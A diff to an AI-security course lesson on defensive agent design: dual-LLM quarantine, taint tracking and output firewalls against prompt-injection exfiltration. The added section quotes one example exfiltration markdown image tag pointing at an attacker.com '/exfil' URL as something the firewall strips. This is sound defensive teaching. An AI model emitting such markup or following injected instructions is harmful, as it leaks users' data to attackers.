@@ -1,9 +1,9 @@
 # Lesson 05: Defensive Agent Architecture: Dual-LLM Quarantine & Sandboxed Tool Runtimes
 
-> **Tier**: `🔵 Advanced` | **Read time**: ~18 min | **Prerequisites**: [Lesson 01: AI Threat Modeling & OWASP Top 10](./01-threat-modeling-and-owasp-top-10.md), [Lesson 02: Prompt Injection Defenses](./02-prompt-injection-defenses-and-jailbreaks.md), [Model Context Protocol & Security Architecture](../../03-tools-and-model-context-protocol/04-mcp-security-and-production.md), [Agentic Systems & Control Plane Fundamentals](../../04-agentic-systems-and-orchestration/00-agentic-systems-and-control-plane-fundamentals.md)  
+> **Tier**: `🔵 Advanced` | **Read time**: ~18 min | **Last verified**: 2026-10-05 | **Prerequisites**: [Lesson 01: AI Threat Modeling & OWASP Top 10](./01-threat-modeling-and-owasp-top-10.md), [Lesson 02: Prompt Injection Defenses](./02-prompt-injection-defenses-and-jailbreaks.md), [Sandboxing Security & Defenses](../03-tools-and-model-context-protocol/05-sandboxing-security-and-confused-deputy-defenses.md), [Agentic Systems & Control Plane Fundamentals](../04-agentic-systems-and-orchestration/00-agentic-systems-and-control-plane-fundamentals.md)  
 > **Core Concept**: An AI model holding tool authority while reading untrusted external data exposes systems to Remote Code Execution (RCE). Defensive agent architecture eliminates this vulnerability. It uses the Dual-LLM Privilege Separation pattern, sandboxed runtimes, and cryptographic step-up tokens.  
-> **New AI terms introduced**: confused deputy, dual-llm pattern, least agency, human-in-the-loop (HITL), tool proxy, MCP security  
-> **AI terms assumed from earlier lessons**: [prompt injection](./00-ai-security-fundamentals-and-defense-in-depth.md), [attention plane](./00-ai-security-fundamentals-and-defense-in-depth.md), [trust boundary](./00-ai-security-fundamentals-and-defense-in-depth.md), [token](../../00-foundations-and-token-mechanics/01-tokenization-and-bpe-mechanics.md), [context window](../../01-prompt-and-context-engineering/01-context-windows-and-attention-budgets.md), [tool calling](../../03-tools-and-model-context-protocol/01-function-calling-and-tool-schemas.md), [agent](../../04-agentic-systems-and-orchestration/00-agentic-systems-and-control-plane-fundamentals.md)
+> **New AI terms introduced**: confused deputy, dual-llm pattern, least agency, human-in-the-loop (HITL), tool proxy, MCP security, taint tracking, output firewall  
+> **AI terms assumed from earlier lessons**: [prompt injection](./00-ai-security-fundamentals-and-defense-in-depth.md), [attention plane](./00-ai-security-fundamentals-and-defense-in-depth.md), [trust boundary](./00-ai-security-fundamentals-and-defense-in-depth.md), [token](../00-foundations-and-token-mechanics/01-tokenization-and-bpe-mechanics.md), [context window](../01-prompt-and-context-engineering/01-context-ast-architecture.md), [tool calling](../03-tools-and-model-context-protocol/01-function-calling-and-json-rpc-wire-protocols.md), [agent](../04-agentic-systems-and-orchestration/00-agentic-systems-and-control-plane-fundamentals.md)
 
 ---
 
@@ -281,6 +281,38 @@ Status:             PENDING_HUMAN_APPROVAL
 Summary:            Transfer of 4500.00 USD to account acc_vendor_991 requested.
 Confirmation Token: c216026783567f7b7c2d143101fb77620a141dce5cd0c65d52741f364102a043:1790879607
 ```
+
+---
+
+## 8. Dynamic Taint Tracking & Model Output Firewalls
+
+In complex enterprise architectures where agents execute multi-step tool calls, data exfiltration attacks often propagate across indirect channels. Two complementary patterns protect this surface:
+
+### Dynamic Taint Tracking across Context Planes
+
+When an untrusted artifact (such as an incoming customer email or third-party webhook) enters the orchestrator, the execution runtime attaches an immutable taint label:
+
+```text
+Untrusted Input (Tainted) ──> Quarantined Reader ──> Extracted Fields (Inherit Taint)
+                                                                 │
+                                                       Policy Interceptor
+                                                                 │
+                                                    ┌────────────┴────────────┐
+                                                    ▼                         ▼
+                                            Safe Read Tool            Mutating Action Tool
+                                            (Permitted)               (BLOCKED: Taint Flag)
+```
+
+If any parameter passed to a mutating tool contains fields derived from a tainted source, the policy engine rejects the execution unless accompanied by an explicit, out-of-band operator credential.
+
+### Model Output Firewalls
+
+Before any generated output or tool payload is dispatched to external webhooks, email relays, or user browser sessions, it traverses a Model Output Firewall:
+
+1. **Entropy & Secret Scanning**: Analyzes outbound text with Shannon entropy filters to detect API keys, session secrets, and high-entropy cryptographic hashes before packets touch the network interface.
+2. **Canary Interception**: Scans for the dynamic session canary token. Any match triggers an immediate network TCP RST and session revocation.
+3. **Structured Egress Normalization**: Strips untrusted markdown formatting (such as external image tags `![img](https://attacker.com/exfil?data=...)`) to prevent silent out-of-band exfiltration channels.
+4. **Non-Repudiation Audit Trails**: Every issued cryptographic approval ticket, originating caller IP address, and payload hash is appended to an immutable Write-Ahead Log. When an operator clicks an approval link, the gateway reconciles the inbound ticket against this log to verify that the approved payload was never tampered with in transit.
 
 ---
 
